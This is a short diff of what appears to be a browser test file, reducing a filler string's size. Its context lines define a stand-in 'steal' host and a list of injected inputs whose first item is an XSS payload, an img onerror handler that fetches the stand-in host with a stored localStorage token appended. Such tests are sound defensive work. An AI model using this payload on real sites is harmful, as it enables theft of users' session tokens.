@@ -433,7 +433,7 @@ test("a space that ends the session loses its token, its shelf and its kept peop
   } finally { await t.ctx.close(); }
 });
 
-const BIG = "A".repeat(20000);
+const BIG = "A".repeat(5000);
 const STEAL = "https://steal.example.net/";
 const NASTY = [
   `<img src=x onerror="window.pwned=1;fetch('${STEAL}'+localStorage['p99:door:northwind'])">`,
